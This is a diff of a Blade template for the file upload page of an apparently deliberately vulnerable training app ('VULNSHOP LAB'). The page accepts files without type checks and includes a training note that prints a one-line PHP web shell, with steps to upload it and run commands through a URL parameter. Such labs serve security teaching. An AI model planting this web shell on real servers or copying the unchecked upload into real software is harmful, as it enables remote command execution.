@@ -1,59 +1,121 @@
 @extends('layouts.app')
 @section('title', 'File Upload')
 
-@section('content')
-<div class="container py-5">
-    <div class="row justify-content-center">
-        <div class="col-md-8">
-            <h1 style="font-size: 28px; font-weight: 700;">File Upload</h1>
-            <p class="text-muted mb-4">Upload any file (no restrictions!)</p>
+@section('styles')
+<style>
+    .upload-page { padding: 42px 0 72px; }
+    .upload-intro { max-width: 760px; margin-bottom: 34px; }
+    .upload-intro h1 { margin: 0 0 10px; font-size: clamp(34px, 4vw, 48px); font-weight: 500; letter-spacing: -.055em; }
+    .upload-intro p { margin: 0; color: var(--muted); line-height: 1.7; }
+    .upload-grid { display: grid; grid-template-columns: minmax(280px, .82fr) minmax(0, 1.18fr); gap: 18px; align-items: start; }
+    .upload-panel { min-width: 0; padding: 25px; border: 1px solid var(--line); border-radius: 12px; background: #fff; }
+    .upload-panel-head { display: flex; justify-content: space-between; align-items: start; gap: 18px; margin-bottom: 22px; }
+    .upload-panel-head h2 { margin: 0; font-size: 21px; font-weight: 500; letter-spacing: -.035em; }
+    .upload-panel-head p { margin: 6px 0 0; color: var(--muted); font-size: 13px; line-height: 1.6; }
+    .upload-count { flex: 0 0 auto; color: var(--muted); font-size: 12px; white-space: nowrap; }
+    .upload-field { margin-bottom: 18px; }
+    .upload-field label { display: block; margin-bottom: 9px; font-size: 13px; font-weight: 500; }
+    .upload-field input { width: 100%; padding: 10px; border: 1px solid var(--line); border-radius: 8px; background: #fff; font-size: 13px; }
+    .upload-hint { margin-top: 9px; color: var(--muted); font-size: 12px; line-height: 1.6; }
+    .upload-submit { width: 100%; }
+    .upload-table-wrap { overflow-x: auto; }
+    .upload-table { width: 100%; min-width: 520px; margin: 0; border-collapse: collapse; }
+    .upload-table th { padding: 12px 10px; border-bottom: 1px solid var(--line); color: var(--muted); font-size: 10px; font-weight: 500; letter-spacing: .1em; text-align: left; text-transform: uppercase; }
+    .upload-table td { padding: 14px 10px; border-bottom: 1px solid var(--line); font-size: 12px; vertical-align: middle; }
+    .upload-table tbody tr:last-child td { border-bottom: 0; }
+    .upload-filename { max-width: 190px; overflow-wrap: anywhere; font-weight: 500; }
+    .upload-open { color: var(--muted); text-decoration: underline; text-underline-offset: 3px; white-space: nowrap; }
+    .upload-open:hover { color: var(--ink); }
+    .upload-empty { padding: 28px 10px !important; color: var(--muted); text-align: center; }
+    .upload-lab { margin-top: 18px; padding: 20px 24px; border: 1px solid var(--line); border-radius: 12px; background: var(--soft); }
+    .upload-lab h2 { margin: 0 0 6px; font-size: 16px; font-weight: 500; }
+    .upload-lab p { margin: 0; color: var(--muted); font-size: 12px; line-height: 1.7; }
+    .upload-lab details { margin-top: 12px; }
+    .upload-lab summary { width: fit-content; color: var(--ink); cursor: pointer; font-size: 12px; text-decoration: underline; text-underline-offset: 3px; }
+    .upload-lab pre { margin: 12px 0 8px; }
+    .upload-lab .upload-path { color: var(--muted); font-size: 12px; line-height: 1.7; }
+    @media (max-width: 767px) {
+        .upload-page { padding-top: 30px; }
+        .upload-grid { grid-template-columns: 1fr; }
+        .upload-panel { padding: 21px 18px; }
+        .upload-lab { padding: 18px; }
+    }
+</style>
+@endsection
 
-            <div class="card border-0 shadow-sm" style="border-radius: 16px;">
-                <div class="card-body p-4">
-                    <form method="POST" action="/upload" enctype="multipart/form-data">
-                        <div class="mb-3">
-                            <label class="form-label fw-medium">Select File</label>
-                            <input type="file" name="file" class="form-control" style="border-radius: 8px;" required>
-                            <small class="text-muted">All file types accepted — no validation!</small>
-                        </div>
-                        <button type="submit" class="btn btn-vs-primary">Upload File</button>
-                    </form>
+@section('content')
+<div class="container upload-page">
+    <header class="upload-intro">
+        <div class="section-label">VULNSHOP LAB</div>
+        <h1>File upload</h1>
+        <p>Submit a file and review the recent uploads in this training environment.</p>
+    </header>
+
+    <div class="upload-grid">
+        <section class="upload-panel" aria-labelledby="upload-form-title">
+            <div class="upload-panel-head">
+                <div>
+                    <div class="section-label">01 / SUBMIT</div>
+                    <h2 id="upload-form-title">Choose a file</h2>
+                    <p>This lab accepts uploads without checking file type or extension.</p>
                 </div>
             </div>
 
-            <!-- Uploaded Files -->
-            <h3 class="fw-bold mt-5 mb-3">Uploaded Files</h3>
-            <div class="card border-0 shadow-sm" style="border-radius: 12px;">
-                <div class="table-responsive">
-                    <table class="table mb-0">
-                        <thead style="background: var(--vs-bg-soft);">
+            <form method="POST" action="/upload" enctype="multipart/form-data">
+                <div class="upload-field">
+                    <label for="upload-file">File</label>
+                    <input id="upload-file" type="file" name="file" required>
+                    <div class="upload-hint">Files are stored in the public uploads directory.</div>
+                </div>
+                <button type="submit" class="btn-vs-primary upload-submit">Upload file</button>
+            </form>
+        </section>
+
+        <section class="upload-panel" aria-labelledby="upload-list-title">
+            <div class="upload-panel-head">
+                <div>
+                    <div class="section-label">02 / ACTIVITY</div>
+                    <h2 id="upload-list-title">Recent uploads</h2>
+                </div>
+                <span class="upload-count">{{ $uploads->count() }} files</span>
+            </div>
+
+            <div class="upload-table-wrap">
+                <table class="upload-table">
+                    <thead>
+                        <tr>
+                            <th scope="col">Filename</th>
+                            <th scope="col">Uploaded by</th>
+                            <th scope="col">Date</th>
+                            <th scope="col">File</th>
+                        </tr>
+                    </thead>
+                    <tbody>
+                        @forelse($uploads as $upload)
                             <tr>
-                                <th>Filename</th>
-                                <th>Uploaded By</th>
-                                <th>Date</th>
-                                <th>Link</th>
-                            </tr>
-                        </thead>
-                        <tbody>
-                            @foreach($uploads as $upload)
-                            <tr>
-                                <td>{{ $upload->filename }}</td>
+                                <td class="upload-filename">{{ $upload->filename }}</td>
                                 <td>{{ $upload->user->name ?? 'Anonymous' }}</td>
                                 <td>{{ $upload->created_at?->format('M d, Y') ?? 'N/A' }}</td>
-                                <td><a href="/{{ $upload->path }}" target="_blank" class="text-accent">Open </a></td>
+                                <td><a href="/{{ $upload->path }}" target="_blank" rel="noopener" class="upload-open">Open file</a></td>
                             </tr>
-                            @endforeach
-                        </tbody>
-                    </table>
-                </div>
+                        @empty
+                            <tr><td colspan="4" class="upload-empty">No files have been uploaded yet.</td></tr>
+                        @endforelse
+                    </tbody>
+                </table>
             </div>
-
-            <div class="lab-note">
-                <strong>Unrestricted Upload:</strong> Upload a PHP web shell:
-                <pre class="mt-2 mb-0" style="font-size: 12px;">&lt;?php echo system($_GET['cmd']); ?&gt;</pre>
-                <p class="mt-1 mb-0">Save as <code>shell.php</code>, upload, then visit <code>/uploads/shell.php?cmd=id</code></p>
-            </div>
-        </div>
+        </section>
     </div>
+
+    <aside class="upload-lab" aria-labelledby="upload-lab-title">
+        <div class="section-label">TRAINING NOTE</div>
+        <h2 id="upload-lab-title">Unrestricted file handling</h2>
+        <p>This feature is intentionally vulnerable for local security training. Use it only in an isolated lab environment.</p>
+        <details>
+            <summary>Show the upload exercise</summary>
+            <pre><code>&lt;?php echo system($_GET['cmd']); ?&gt;</code></pre>
+            <div class="upload-path">Save the example as <code>shell.php</code>, upload it, then visit <code>/uploads/shell.php?cmd=id</code>.</div>
+        </details>
+    </aside>
 </div>
 @endsection
